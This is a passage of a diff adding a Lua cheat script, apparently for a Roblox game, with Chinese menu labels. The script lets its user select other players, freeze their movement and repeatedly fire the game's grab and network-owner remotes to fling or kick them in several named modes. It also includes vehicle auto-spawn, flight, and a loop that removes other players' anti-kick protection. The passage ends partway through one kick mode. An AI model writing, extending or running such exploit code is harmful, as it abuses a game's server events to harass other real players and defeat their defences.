+        return username and Players:FindFirstChild(username) or Players:FindFirstChild(selection)
+    end
+
+    local function restartCurrentKickMode()
+        if autoSitEnabled and triggerActiveMode then
+            triggerActiveMode(true)
+        end
+    end
+
+    local _, KickTab = pcall(function()
+        return gk_MainWindow:MakeTab({Name = "巨人踢專區 🦶", Icon = "rbxassetid://7733916988", PremiumOnly = false})
+    end)
+
+    KickTab:AddSection({Name = "--- [ 選擇打擊目標與模式 ] ---"})
+
+    local gk_PlayerDropdown = KickTab:AddDropdown({
+        Name = "選擇主打擊目標", Default = "", Options = getPlayerListFormatted(),
+        Callback = function(val)
+            local prevTarget = selectedTargetPlayer
+            selectedTargetPlayer = getPlayerFromSelection(val)
+            if prevTarget and prevTarget ~= selectedTargetPlayer then
+                GKLib.FreezeTargetAction(prevTarget, false)
+            end
+            restartCurrentKickMode()
+        end
+    })
+
+    local gk_LeftDropdown = KickTab:AddDropdown({
+        Name = "【雙踢】左手抓取目標", Default = "", Options = getPlayerListFormatted(),
+        Callback = function(val)
+            local prevTarget = selectedLeftTarget
+            selectedLeftTarget = getPlayerFromSelection(val)
+            if prevTarget and prevTarget ~= selectedLeftTarget and prevTarget ~= selectedRightTarget then
+                GKLib.FreezeTargetAction(prevTarget, false)
+            end
+            restartCurrentKickMode()
+        end
+    })
+
+    local gk_RightDropdown = KickTab:AddDropdown({
+        Name = "【雙踢】右手抓取目標", Default = "", Options = getPlayerListFormatted(),
+        Callback = function(val)
+            local prevTarget = selectedRightTarget
+            selectedRightTarget = getPlayerFromSelection(val)
+            if prevTarget and prevTarget ~= selectedRightTarget and prevTarget ~= selectedLeftTarget then
+                GKLib.FreezeTargetAction(prevTarget, false)
+            end
+            restartCurrentKickMode()
+        end
+    })
+
+    local function refreshAllDropdowns()
+        local list = getPlayerListFormatted()
+        pcall(function()
+            if gk_PlayerDropdown and gk_PlayerDropdown.Refresh then gk_PlayerDropdown:Refresh(list, true) end
+            if gk_LeftDropdown and gk_LeftDropdown.Refresh then gk_LeftDropdown:Refresh(list, true) end
+            if gk_RightDropdown and gk_RightDropdown.Refresh then gk_RightDropdown:Refresh(list, true) end
+        end)
+    end
+
+    Players.PlayerAdded:Connect(function()
+        task.wait(0.5)
+        refreshAllDropdowns()
+    end)
+
+    Players.PlayerRemoving:Connect(function(plr)
+        frozenTargets[plr] = nil
+        task.wait(0.5)
+        refreshAllDropdowns()
+    end)
+
+    KickTab:AddButton({
+        Name = "🔄 手動刷新所有玩家列表",
+        Callback = function()
+            refreshAllDropdowns()
+        end
+    })
+
+    KickTab:AddDropdown({
+        Name = "選擇自動執行模式", Default = "67踢", Options = {"巨人踢 v1", "67踢", "上下踢", "上下踢（進階版）", "斜踢", "甩尾踢", "360度踢", "背甩踢", "雙踢模式"},
+        Callback = function(val)
+            selectedKickMode = val
+            restartCurrentKickMode()
+        end
+    })
+
+    KickTab:AddSection({Name = "--- [ 巨人自動化與飛行 ] ---"})
+    local autoSpawnEnabled, autoSpawnThread = false, nil
+    KickTab:AddToggle({
+        Name = "🤖 自動維持召喚巨人 (Auto Spawn)", Default = false,
+        Callback = function(state)
+            autoSpawnEnabled = state
+            if autoSpawnThread then task.cancel(autoSpawnThread) autoSpawnThread = nil end
+            if state then
+                autoSpawnThread = task.spawn(function()
+                    while autoSpawnEnabled do
+                        if not GKLib.getToy("CreatureBlobman") then GKLib.spawnToy("CreatureBlobman") end
+                        task.wait(0.5)
+                    end
+                end)
+            end
+        end
+    })
+
+    -- ⚡ 強化：一旦離開巨人坐著狀態立刻執行坐下巨人
+    local autoSitThread = nil
+    local seatWatcherConn = nil
+    local charAddedConn = nil
+    local isSittingNow = false
+    local lastSitAttempt = 0
+
+    local function enforceSitImmediately()
+        if not autoSitEnabled then return end
+        if isSittingNow then return end
+        if tick() - lastSitAttempt < 0.08 then return end
+        if GKLib.isSittingOnBlobman() then return end
+
+        isSittingNow = true
+        lastSitAttempt = tick()
+        pcall(function()
+            GKLib.ensureSitBlobman()
+        end)
+        isSittingNow = false
+    end
+
+    local function bindCharacterSeatWatcher(char)
+        if seatWatcherConn then
+            seatWatcherConn:Disconnect()
+            seatWatcherConn = nil
+        end
+        if not char then return end
+
+        local hum = char:FindFirstChildOfClass("Humanoid") or char:WaitForChild("Humanoid", 3)
+        if hum then
+            seatWatcherConn = hum:GetPropertyChangedSignal("SeatPart"):Connect(function()
+                if autoSitEnabled and not GKLib.isSittingOnBlobman() then
+                    task.defer(enforceSitImmediately)
+                end
+            end)
+        end
+    end
+
+    charAddedConn = LocalPlayer.CharacterAdded:Connect(function(newChar)
+        bindCharacterSeatWatcher(newChar)
+        if autoSitEnabled then
+            task.defer(enforceSitImmediately)
+        end
+    end)
+
+    if LocalPlayer.Character then
+        bindCharacterSeatWatcher(LocalPlayer.Character)
+    end
+
+    KickTab:AddToggle({
+        Name = "💺 自動保持坐上巨人並啟動踢人 (Auto Sit)", Default = false,
+        Callback = function(state)
+            autoSitEnabled = state
+            if autoSitThread then task.cancel(autoSitThread) autoSitThread = nil end
+            if state then
+                bindCharacterSeatWatcher(LocalPlayer.Character)
+                enforceSitImmediately()
+                autoSitThread = task.spawn(function()
+                    while autoSitEnabled do
+                        if not GKLib.isSittingOnBlobman() then
+                            enforceSitImmediately()
+                        end
+                        RunService.Heartbeat:Wait()
+                    end
+                end)
+                restartCurrentKickMode()
+            else
+                if triggerActiveMode then triggerActiveMode(false) end
+                GKLib.resetHands()
+            end
+        end
+    })
+
+    -- ✈️ 巨人飛行控制與設定
+    local flightSpeed = 60
+    KickTab:AddSlider({Name = "✈️ 飛行速度", Min = 10, Max = 200, Default = 60, Increment = 5, ValueName = "studs/s", Callback = function(v) flightSpeed = v end})
+
+    local mobileFlyUpState = false
+    local mobileFlyDownState = false
+
+    KickTab:AddToggle({
+        Name = "🚀 [手機專用] 按住飛行：上昇", Default = false,
+        Callback = function(v) mobileFlyUpState = v end
+    })
+
+    KickTab:AddToggle({
+        Name = "🔻 [手機專用] 按住飛行：下降", Default = false,
+        Callback = function(v) mobileFlyDownState = v end
+    })
+
+    local giantFlightEnabled, giantFlightThread = false, nil
+    local function toggleGiantFlight(on)
+        if giantFlightThread then task.cancel(giantFlightThread) giantFlightThread = nil end
+        giantFlightEnabled = on
+        if not on then return end
+
+        giantFlightThread = task.spawn(function()
+            while giantFlightEnabled do
+                local dt = RunService.Heartbeat:Wait()
+                if GKLib.isSittingOnBlobman() then
+                    local blob, blobRoot = GKLib.EnsureReadyForKick()
+                    local camera = Workspace.CurrentCamera
+                    if blobRoot and camera then
+                        local camCF = camera.CFrame
+                        local lookVec = camCF.LookVector
+                        local rightVec = camCF.RightVector
+
+                        local moveDir = Vector3.zero
+
+                        if UserInputService:IsKeyDown(Enum.KeyCode.W) then moveDir = moveDir + lookVec end
+                        if UserInputService:IsKeyDown(Enum.KeyCode.S) then moveDir = moveDir - lookVec end
+                        if UserInputService:IsKeyDown(Enum.KeyCode.A) then moveDir = moveDir - rightVec end
+                        if UserInputService:IsKeyDown(Enum.KeyCode.D) then moveDir = moveDir + rightVec end
+                        if UserInputService:IsKeyDown(Enum.KeyCode.Space) then moveDir = moveDir + Vector3.new(0, 1, 0) end
+                        if UserInputService:IsKeyDown(Enum.KeyCode.LeftControl) or UserInputService:IsKeyDown(Enum.KeyCode.LeftShift) then moveDir = moveDir - Vector3.new(0, 1, 0) end
+
+                        local hum = GKLib.getHum()
+                        if hum and hum.MoveDirection.Magnitude > 0 then
+                            local charRoot = GKLib.getRoot()
+                            if charRoot then
+                                local relMove = charRoot.CFrame:VectorToObjectSpace(hum.MoveDirection)
+                                moveDir = moveDir + (lookVec * (-relMove.Z)) + (rightVec * relMove.X)
+                            end
+                        end
+
+                        if mobileFlyUpState then moveDir = moveDir + Vector3.new(0, 1, 0) end
+                        if mobileFlyDownState then moveDir = moveDir - Vector3.new(0, 1, 0) end
+
+                        local currentPos = blobRoot.Position
+                        if moveDir.Magnitude > 0 then
+                            currentPos = currentPos + (moveDir.Unit * flightSpeed * dt)
+                        end
+
+                        GKLib.ApplyCFrame(blobRoot, CFrame.new(currentPos, currentPos + lookVec))
+                        GKLib.SetNetworkOwner(blobRoot, CFrame.new(currentPos, currentPos + lookVec))
+                    end
+                end
+            end
+        end)
+    end
+
+    KickTab:AddToggle({
+        Name = "✈️ 開啟巨人飛行 (朝準星方向移動)", Default = false,
+        Callback = function(on) toggleGiantFlight(on) end
+    })
+
+    KickTab:AddButton({
+        Name = "🧹 清理/銷毀 Blobman 載具 (含重製雙手與事件發送)",
+        Callback = function()
+            GKLib.resetHands()
+            GKLib.destroyToy("CreatureBlobman")
+        end
+    })
+
+    -- ==========================================
+    -- 3. 防踢與移除防踢功能
+    -- ==========================================
+    local sprayAntiKickEnabled, sprayAntiKickThread = false, nil
+    local function toggleSprayCanAntiKick(on)
+        if sprayAntiKickThread then task.cancel(sprayAntiKickThread) sprayAntiKickThread = nil end
+        sprayAntiKickEnabled = on
+        if not on then return end
+
+        sprayAntiKickThread = task.spawn(function()
+            while sprayAntiKickEnabled do
+                local target = selectedTargetPlayer
+                if not GKLib.IsTargetValid(target) then
+                    task.wait(0.5)
+                else
+                    local can = GKLib.getToy("SprayCanWD") or GKLib.getToy("SprayCan") or GKLib.spawnToy("SprayCanWD")
+                    local canPart = can and (can:IsA("BasePart") and can or can:FindFirstChild("Handle") or can:FindFirstChildWhichIsA("BasePart") or can.PrimaryPart)
+                    if canPart then
+                        GKLib.SetNetworkOwner(canPart)
+                        local pitchSpeed, pitchAngleRange = 10, math.rad(40)
+                        while sprayAntiKickEnabled and GKLib.IsTargetValid(selectedTargetPlayer) and selectedTargetPlayer == target and can and can.Parent do
+                            local tRoot = target.Character and target.Character:FindFirstChild("HumanoidRootPart")
+                            if not tRoot then break end
+
+                            local backPos = tRoot.Position - (tRoot.CFrame.LookVector * 2.5) + Vector3.new(0, 0.5, 0)
+                            local baseCF = CFrame.lookAt(backPos, tRoot.Position)
+                            local pitch = math.sin(tick() * pitchSpeed) * pitchAngleRange
+
+                            GKLib.ApplyCFrame(canPart, baseCF * CFrame.Angles(pitch, 0, 0))
+                            GKLib.SetNetworkOwner(canPart, baseCF)
+                            RunService.Heartbeat:Wait()
+                        end
+                    else
+                        task.wait(0.2)
+                    end
+                end
+            end
+        end)
+    end
+
+    -- 留空 {} 則預設掃描所有其他玩家；也可填入指定玩家名稱，例如 { "Player1" }
+    local removeAntiKickTargetNames = {}
+    local removeAntiKickEnabled, removeAntiKickThread = false, nil
+    local function toggleRemoveAntiKick(on)
+        if removeAntiKickThread then task.cancel(removeAntiKickThread) removeAntiKickThread = nil end
+        removeAntiKickEnabled = on
+        if not on then return end
+
+        removeAntiKickThread = task.spawn(function()
+            while removeAntiKickEnabled do
+                GKLib.RemoveAntiKickStep(removeAntiKickTargetNames)
+                task.wait(0.05)
+            end
+        end)
+    end
+
+    -- ==========================================
+    -- 4. 踢人模式（全模式強制凍結目標動作 & 關閉必定解凍）
+    -- ==========================================
+
+    -- 巨人踢 v1
+    local kickV1Enabled, kickV1Thread = false, nil
+    local function toggleV1Kick(on)
+        if kickV1Thread then task.cancel(kickV1Thread) kickV1Thread = nil end
+        kickV1Enabled = on
+        if not on then
+            GKLib.resetHands()
+            return
+        end
+
+        kickV1Thread = task.spawn(function()
+            local GE = ReplicatedStorage:WaitForChild("GrabEvents")
+            local REMOTE_DELAY = 0.002
+            local lastRemote = 0
+            local activeTarget = nil
+
+            while kickV1Enabled and autoSitEnabled do
+                local target = selectedTargetPlayer
+                if activeTarget and activeTarget ~= target then
+                    GKLib.FreezeTargetAction(activeTarget, false)
+                    activeTarget = nil
+                end
+
+                if not GKLib.IsTargetValid(target) then
+                    if activeTarget then
+                        GKLib.FreezeTargetAction(activeTarget, false)
+                        activeTarget = nil
+                    end
+                    task.wait(0.2)
+                else
+                    activeTarget = target
+                    local blob, blobRoot, CG, CD = GKLib.EnsureReadyForKick()
+                    if not blob or not blobRoot then
+                        task.wait(0.5)
+                    else
+                        local savedPos = blobRoot.CFrame
+                        local dragging = false
+                        local grabStartTime = 0
+
+                        while kickV1Enabled and autoSitEnabled and GKLib.IsTargetValid(target) and selectedTargetPlayer == target do
+                            local seat = GKLib.getBlobmanSeat()
+                            if not seat then break end
+                            blob = seat.Parent
+                            blobRoot = blob:FindFirstChild("HumanoidRootPart") or blob.PrimaryPart
+
+                            local tChar = target.Character
+                            local tRoot = tChar and tChar:FindFirstChild("HumanoidRootPart")
+                            local tHum = tChar and tChar:FindFirstChild("Humanoid")
+
+                            if tRoot and tHum and tHum.Health > 0 and blobRoot then
+                                GKLib.FreezeTargetAction(target, true)
+                                tRoot.Velocity = Vector3.zero
+
+                                if not dragging then
+                                    GKLib.ApplyCFrame(blobRoot, tRoot.CFrame)
+
+                                    if tick() - lastRemote >= REMOTE_DELAY then
+                                        lastRemote = tick()
+                                        pcall(function()
+                                            GE.SetNetworkOwner:FireServer(tRoot, blobRoot.CFrame)
+                                            GE.DestroyGrabLine:FireServer(tRoot)
+                                        end)
+                                    end
+
+                                    if grabStartTime == 0 then
+                                        grabStartTime = tick()
+                                    end
+
+                                    if tick() - grabStartTime > 0.35 then
+                                        dragging = true
+                                        grabStartTime = 0
+                                        local R_Det = blob:FindFirstChild("RightDetector")
+                                        GKLib.ReturnBlobToSavedPos(blobRoot, target, CG, GE, R_Det, savedPos, function()
+                                            return kickV1Enabled and autoSitEnabled and GKLib.IsTargetValid(target) and selectedTargetPlayer == target
+                                        end)
+                                    end
+                                else
+                                    GKLib.ApplyCFrame(blobRoot, savedPos)
+                                    local lockPos = savedPos * CFrame.new(0, 23, 0)
+                                    GKLib.KeepUpright(tRoot, lockPos)
+
+                                    if tick() - lastRemote >= REMOTE_DELAY then
+                                        lastRemote = tick()
+                                        pcall(function()
+                                            GE.SetNetworkOwner:FireServer(tRoot, lockPos)
+                                            GE.DestroyGrabLine:FireServer(tRoot)
+
+                                            local R_Det = blob:FindFirstChild("RightDetector")
+                                            local weld = R_Det and (R_Det:FindFirstChild("RightWeld") or R_Det:FindFirstChildWhichIsA("Weld"))
+                                            if R_Det and weld and CD and CG then
+                                                CD:FireServer(weld)
+                                                CG:FireServer(R_Det, tRoot, weld)
+                                            end
+                                        end)
+                                    end
+                                end
+                            else
+                                dragging = false
+                                grabStartTime = 0
+                            end
+
+                            RunService.Heartbeat:Wait()
+                        end
+                        GKLib.FreezeTargetAction(target, false)
+                        if blobRoot and savedPos then
+                            GKLib.ApplyCFrame(blobRoot, savedPos)
+                        end
+                    end
+                end
+                RunService.Heartbeat:Wait()
+            end
+            GKLib.resetHands()
+        end)
+    end
+
+    -- 67踢
+    local kick67Enabled, kick67Thread = false, nil
+    local function toggle67Kick(on)
+        if kick67Thread then task.cancel(kick67Thread) kick67Thread = nil end
+        kick67Enabled = on
+        if not on then
+            GKLib.resetHands()
+            return
+        end
+
+        kick67Thread = task.spawn(function()
+            local teleportIndex, packetTimer = 0, 0
+            local SavedPos = nil
+            local activeTarget = nil
+
+            while kick67Enabled and autoSitEnabled do
+                local blob, blobRoot, CG, CD, GE = GKLib.EnsureReadyForKick()
+                if not blob or not blobRoot then
+                    task.wait(0.5)
+                else
+                    local target = selectedTargetPlayer
+                    if activeTarget and activeTarget ~= target then
+                        GKLib.FreezeTargetAction(activeTarget, false)
+                        activeTarget = nil
+                    end
+
+                    if not GKLib.IsTargetValid(target) then
+                        if activeTarget then
+                            GKLib.FreezeTargetAction(activeTarget, false)
+                            activeTarget = nil
+                        end
+                        SavedPos = nil
+                        task.wait(0.2)
+                    else
+                        activeTarget = target
+                        GKLib.FreezeTargetAction(target, true)
+                        if not SavedPos then SavedPos = blobRoot.CFrame end
+                        local R_Det, L_Det = blob:FindFirstChild("RightDetector"), blob:FindFirstChild("LeftDetector")
+                        local tRoot = target.Character and target.Character:FindFirstChild("HumanoidRootPart")
+
+                        if tRoot and SavedPos and (tRoot.Position - SavedPos.Position).Magnitude > 25 then
+                            GKLib.GrabTargetAtPos(blobRoot, target, CG, GE, R_Det, function() return kick67Enabled and autoSitEnabled end, SavedPos)
+                        end
+
+                        if GKLib.IsTargetValid(target) and selectedTargetPlayer == target and SavedPos then
+                            GKLib.ApplyCFrame(blobRoot, SavedPos)
+                            teleportIndex = (teleportIndex + 1) % 2
+                            local targetPosCF = (teleportIndex == 0) and (SavedPos * CFrame.new(5, 18, -3)) or (SavedPos * CFrame.new(-5, 18, -3))
+                            local currentDet = (teleportIndex == 0) and R_Det or L_Det
+
+                            if tick() - packetTimer > 0.005 then
+                                packetTimer = tick()
+                                GKLib.ProcessSingleTargetKick(GE, CG, CD, currentDet, target, targetPosCF, true)
+                            end
+                        elseif blobRoot and SavedPos then
+                            GKLib.ApplyCFrame(blobRoot, SavedPos)
+                        end
+                        RunService.Heartbeat:Wait()
+                    end
+                end
+            end
+            GKLib.resetHands()
+        end)
+    end
+
+    -- 上下踢
+    local updownEnabled, updownThread = false, nil
+    local function toggleUpDownKick(on)
+        if updownThread then task.cancel(updownThread) updownThread = nil end
+        updownEnabled = on
+        if not on then
+            GKLib.resetHands()
+            return
+        end
+
+        updownThread = task.spawn(function()
+            local packetTimer, cycleTime = 0, 0.05
+            local SavedPos = nil
+            local activeTarget = nil
+
+            while updownEnabled and autoSitEnabled do
+                local blob, blobRoot, CG, CD, GE = GKLib.EnsureReadyForKick()
+                if not blob or not blobRoot then
+                    task.wait(0.5)
+                else
+                    local target = selectedTargetPlayer
+                    if activeTarget and activeTarget ~= target then
+                        GKLib.FreezeTargetAction(activeTarget, false)
+                        activeTarget = nil
+                    end
+
+                    if not GKLib.IsTargetValid(target) then
+                        if activeTarget then
+                            GKLib.FreezeTargetAction(activeTarget, false)
+                            activeTarget = nil
+                        end
+                        SavedPos = nil
+                        task.wait(0.2)
+                    else
+                        activeTarget = target
+                        GKLib.FreezeTargetAction(target, true)
+                        if not SavedPos then SavedPos = blobRoot.CFrame end
+                        local R_Det = blob:FindFirstChild("RightDetector")
+                        local tRoot = target.Character and target.Character:FindFirstChild("HumanoidRootPart")
+
+                        if tRoot and SavedPos and (tRoot.Position - SavedPos.Position).Magnitude > 25 then
+                            GKLib.GrabTargetAtPos(blobRoot, target, CG, GE, R_Det, function() return updownEnabled and autoSitEnabled end, SavedPos)
+                        end
+
+                        if GKLib.IsTargetValid(target) and selectedTargetPlayer == target and SavedPos then
+                            GKLib.ApplyCFrame(blobRoot, SavedPos)
+                            local offsetY = ((math.floor(tick() / cycleTime) % 2) == 0) and 18 or -5
+                            local lockPosCF = SavedPos * CFrame.new(0, offsetY, -5)
+
+                            if tick() - packetTimer > 0.02 then
+                                packetTimer = tick()
+                                GKLib.ProcessSingleTargetKick(GE, CG, CD, R_Det, target, lockPosCF, true)
+                            end
+                        elseif blobRoot and SavedPos then
+                            GKLib.ApplyCFrame(blobRoot, SavedPos)
+                        end
+                        RunService.Heartbeat:Wait()
+                    end
+                end
+            end
+            GKLib.resetHands()
+        end)
+    end
+
+    -- 上下踢（進階版）
+    local advUpEnabled, advUpThread = false, nil
+    local function toggleAdvUpKick(on)
+        if advUpThread then task.cancel(advUpThread) advUpThread = nil end
+        advUpEnabled = on
+        if not on then
+            GKLib.resetHands()
+            return
+        end
+
+        advUpThread = task.spawn(function()
+            local packetTimer = 0
+            local SavedPos = nil
+            local activeTarget = nil
+
+            while advUpEnabled and autoSitEnabled do
+                local blob, blobRoot, CG, CD, GE = GKLib.EnsureReadyForKick()
+                if not blob or not blobRoot then
+                    task.wait(0.5)
+                else
+                    local target = selectedTargetPlayer
+                    if activeTarget and activeTarget ~= target then
+                        GKLib.FreezeTargetAction(activeTarget, false)
+                        activeTarget = nil
+                    end
+
+                    if not GKLib.IsTargetValid(target) then
+                        if activeTarget then
+                            GKLib.FreezeTargetAction(activeTarget, false)
+                            activeTarget = nil
+                        end
+                        SavedPos = nil
+                        task.wait(0.2)
+                    else
+                        activeTarget = target
+                        GKLib.FreezeTargetAction(target, true)
+                        if not SavedPos then SavedPos = blobRoot.CFrame end
+                        local R_Det = blob:FindFirstChild("RightDetector")
+                        local tRoot = target.Character and target.Character:FindFirstChild("HumanoidRootPart")
+
+                        if tRoot and SavedPos and (tRoot.Position - SavedPos.Position).Magnitude > 20 then
+                            GKLib.GrabTargetAtPos(blobRoot, target, CG, GE, R_Det, function() return advUpEnabled and autoSitEnabled end, SavedPos)
+                        end
+
+                        if GKLib.IsTargetValid(target) and selectedTargetPlayer == target and SavedPos then
+                            GKLib.ApplyCFrame(blobRoot, SavedPos)
+                            local lockPosCF = SavedPos * CFrame.new(0, 18, -5)
+
+                            if tick() - packetTimer > 0.02 then
+                                packetTimer = tick()
+                                GKLib.ProcessSingleTargetKick(GE, CG, CD, R_Det, target, lockPosCF, true)
+                            end
+                        else
+                            if blobRoot and SavedPos then GKLib.ApplyCFrame(blobRoot, SavedPos) end
+                        end
+                        RunService.Heartbeat:Wait()
+                    end
+                end
+            end
+            GKLib.resetHands()
+        end)
+    end
+
+    -- 斜踢
+    local slantKickEnabled, slantKickThread = false, nil
+    local function toggleSlantKick(on)
+        if slantKickThread then task.cancel(slantKickThread) slantKickThread = nil end
+        slantKickEnabled = on
+        if not on then
+            GKLib.resetHands()
+            return
+        end
+
+        slantKickThread = task.spawn(function()
+            local packetTimer = 0
+            local SavedPos = nil
+            local activeTarget = nil
+
+            while slantKickEnabled and autoSitEnabled do
+                local blob, blobRoot, CG, CD, GE = GKLib.EnsureReadyForKick()
+                if not blob or not blobRoot then
+                    task.wait(0.5)
+                else
+                    local target = selectedTargetPlayer
+                    if activeTarget and activeTarget ~= target then
+                        GKLib.FreezeTargetAction(activeTarget, false)
+                        activeTarget = nil
+                    end
+
+                    if not GKLib.IsTargetValid(target) then
+                        if activeTarget then
+                            GKLib.FreezeTargetAction(activeTarget, false)
+                            activeTarget = nil
+                        end
+                        SavedPos = nil
+                        task.wait(0.2)
+                    else
+                        activeTarget = target
+                        GKLib.FreezeTargetAction(target, true)
+                        if not SavedPos then SavedPos = blobRoot.CFrame end
+                        local R_Det = blob:FindFirstChild("RightDetector")
+                        local tRoot = target.Character and target.Character:FindFirstChild("HumanoidRootPart")
+
+                        if tRoot and SavedPos and (tRoot.Position - SavedPos.Position).Magnitude > 20 then
+                            GKLib.GrabTargetAtPos(blobRoot, target, CG, GE, R_Det, function() return slantKickEnabled and autoSitEnabled end, SavedPos)
+                        end
+
+                        if GKLib.IsTargetValid(target) and selectedTargetPlayer == target and SavedPos then
+                            GKLib.ApplyCFrame(blobRoot, SavedPos)
+                            local pos = (SavedPos * CFrame.new(0, 15, -4)).Position
+                            local _, yAngle, _ = SavedPos:ToOrientation()
+                            local slantCF = CFrame.new(pos) * CFrame.Angles(math.rad(35), yAngle, math.rad(20))
+
+                            if tick() - packetTimer > 0.02 then
+                                packetTimer = tick()
+                                GKLib.ProcessSingleTargetKick(GE, CG, CD, R_Det, target, slantCF, true)
+                            end
+                        else
+                            if blobRoot and SavedPos then GKLib.ApplyCFrame(blobRoot, SavedPos) end
+                        end
+                        RunService.Heartbeat:Wait()
+                    end
+                end
+            end
+            GKLib.resetHands()
+        end)
+    end
+
+    -- 甩尾踢
+    local driftKickEnabled, driftKickThread = false, nil
+    local orbitRadius, orbitSpeed2, orbitAngle = 15, 2, 0
+    KickTab:AddSlider({Name = "繞圈半徑", Min = 5, Max = 30, Default = 15, Increment = 1, ValueName = "m", Callback = function(v) orbitRadius = v end})
+    KickTab:AddSlider({Name = "繞圈速度", Min = 1, Max = 100, Default = 2, Increment = 1, ValueName = "速度", Callback = function(v) orbitSpeed2 = v end})
+
+    local function toggleDriftKick(on)
+        if driftKickThread then task.cancel(driftKickThread) driftKickThread = nil end
+        driftKickEnabled = on
+        if not on then
+            orbitAngle = 0
+            GKLib.resetHands()
+            return
+        end
+
+        driftKickThread = task.spawn(function()
+            local packetTimer = 0
+            local SavedPos = nil
+            local activeTarget = nil
+
+            while driftKickEnabled and autoSitEnabled do
+                local dt = RunService.Heartbeat:Wait()
+                local blob, blobRoot, CG, CD, GE = GKLib.EnsureReadyForKick()
+                if not blob or not blobRoot then
+                    task.wait(0.5)
+                else
+                    local target = selectedTargetPlayer
+                    if activeTarget and activeTarget ~= target then
+                        GKLib.FreezeTargetAction(activeTarget, false)
+                        activeTarget = nil
+                    end
+
+                    if not GKLib.IsTargetValid(target) then
+                        if activeTarget then
+                            GKLib.FreezeTargetAction(activeTarget, false)
+                            activeTarget = nil
+                        end
+                        SavedPos = nil
+                        task.wait(0.2)
+                    else
+                        activeTarget = target
+                        GKLib.FreezeTargetAction(target, true)
+                        if not SavedPos then SavedPos = blobRoot.CFrame end
+                        local R_Det = blob:FindFirstChild("RightDetector")
+                        local tRoot = target.Character and target.Character:FindFirstChild("HumanoidRootPart")
+
+                        if tRoot and SavedPos and (tRoot.Position - SavedPos.Position).Magnitude > 25 then
+                            GKLib.GrabTargetAtPos(blobRoot, target, CG, GE, R_Det, function() return driftKickEnabled and autoSitEnabled end, SavedPos)
+                        end
+
+                        if GKLib.IsTargetValid(target) and selectedTargetPlayer == target and SavedPos then
+                            local lockPos = SavedPos * CFrame.new(0, 23, 0)
+                            orbitAngle = (orbitAngle + (dt * orbitSpeed2 * 0.8)) % (math.pi * 2)
+                            local offset = Vector3.new(math.cos(orbitAngle) * orbitRadius, 0, math.sin(orbitAngle) * orbitRadius)
+                            local orbitCFrame = CFrame.new(lockPos.Position + offset, lockPos.Position)
+
+                            GKLib.ApplyCFrame(blobRoot, orbitCFrame)
+
+                            if tick() - packetTimer > 0.02 then
+                                packetTimer = tick()
+                                GKLib.ProcessSingleTargetKick(GE, CG, CD, R_Det, target, lockPos, true)
+                            end
+                        elseif blobRoot and SavedPos then
+                            GKLib.ApplyCFrame(blobRoot, SavedPos)
+                        end
+                    end
+                end
+            end
+            orbitAngle = 0
+            GKLib.resetHands()
+        end)
+    end
+
+    -- 360度踢
+    local circle360Enabled, circle360Thread = false, nil
+    local circle360Angle = 0
+
+    local function toggle360CircleKick(on)
+        if circle360Thread then task.cancel(circle360Thread) circle360Thread = nil end
+        circle360Enabled = on
+        if not on then
+            circle360Angle = 0
+            GKLib.resetHands()
+            return
+        end
+
+        circle360Thread = task.spawn(function()
+            local packetTimer = 0
+            local SavedPos = nil
+            local activeTarget = nil
+
+            while circle360Enabled and autoSitEnabled do
+                local dt = RunService.Heartbeat:Wait()
+                local blob, blobRoot, CG, CD, GE = GKLib.EnsureReadyForKick()
+                if not blob or not blobRoot then
+                    task.wait(0.5)
+                else
+                    local target = selectedTargetPlayer
+                    if activeTarget and activeTarget ~= target then
+                        GKLib.FreezeTargetAction(activeTarget, false)
+                        activeTarget = nil
+                    end
+
+                    if not GKLib.IsTargetValid(target) then
+                        if activeTarget then
+                            GKLib.FreezeTargetAction(activeTarget, false)
+                            activeTarget = nil
+                        end
+                        SavedPos = nil
+                        task.wait(0.2)
+                    else
+                        activeTarget = target
+                        GKLib.FreezeTargetAction(target, true)
+                        if not SavedPos then SavedPos = blobRoot.CFrame end
+                        local R_Det = blob:FindFirstChild("RightDetector")
+                        local tRoot = target.Character and target.Character:FindFirstChild("HumanoidRootPart")
+
+                        if tRoot and SavedPos and (tRoot.Position - SavedPos.Position).Magnitude > 25 then
+                            GKLib.GrabTargetAtPos(blobRoot, target, CG, GE, R_Det, function() return circle360Enabled and autoSitEnabled end, SavedPos)
+                        end
+
+                        if GKLib.IsTargetValid(target) and selectedTargetPlayer == target and SavedPos then
+                            circle360Angle = (circle360Angle + (dt * orbitSpeed2 * 1.2)) % (math.pi * 2)
+                            local centerPos = SavedPos.Position + Vector3.new(0, 18, 0)
+                            local offset = Vector3.new(math.cos(circle360Angle) * orbitRadius, math.sin(circle360Angle * 2) * 4, math.sin(circle360Angle) * orbitRadius)
+                            local giantCF = CFrame.new(centerPos + offset, centerPos)
+
+                            GKLib.ApplyCFrame(blobRoot, giantCF)
+                            local centerTargetCF = SavedPos * CFrame.new(0, 15, -2)
+
+                            if tick() - packetTimer > 0.015 then
+                                packetTimer = tick()
+                                GKLib.ProcessSingleTargetKick(GE, CG, CD, R_Det, target, centerTargetCF, true)
+                            end
+                        elseif blobRoot and SavedPos then
+                            GKLib.ApplyCFrame(blobRoot, SavedPos)
+                        end
+                    end
+                end
+            end
+            circle360Angle = 0
+            GKLib.resetHands()
+        end)
+    end
+
+    -- 背甩踢
+    local backDriftEnabled, backDriftThread = false, nil
+    local backDriftAngle = 0
+
+    local function toggleBackDriftKick(on)
+        if backDriftThread then task.cancel(backDriftThread) backDriftThread = nil end
+        backDriftEnabled = on
+        if not on then
+            backDriftAngle = 0
+            GKLib.resetHands()
+            return
+        end
+
+        backDriftThread = task.spawn(function()
+            local packetTimer = 0
+            local SavedPos = nil
+            local hasReachedHome = false
+            local activeTarget = nil
+
+            while backDriftEnabled and autoSitEnabled do
+                local dt = RunService.Heartbeat:Wait()
+                local blob, blobRoot, CG, CD, GE = GKLib.EnsureReadyForKick()
+                if not blob or not blobRoot then
+                    task.wait(0.5)
+                else
+                    local target = selectedTargetPlayer
+                    if activeTarget and activeTarget ~= target then
+                        GKLib.FreezeTargetAction(activeTarget, false)
+                        activeTarget = nil
+                    end
+
+                    if not GKLib.IsTargetValid(target) then
+                        if activeTarget then
+                            GKLib.FreezeTargetAction(activeTarget, false)
+                            activeTarget = nil
+                        end
+                        SavedPos = nil
+                        hasReachedHome = false
+                        task.wait(0.2)
+                    else
+                        activeTarget = target
+                        GKLib.FreezeTargetAction(target, true)
+                        if not SavedPos then
+                            SavedPos = blobRoot.CFrame
+                            hasReachedHome = false
+                        end
+
+                        local R_Det = blob:FindFirstChild("RightDetector")
+                        local tRoot = target.Character and target.Character:FindFirstChild("HumanoidRootPart")
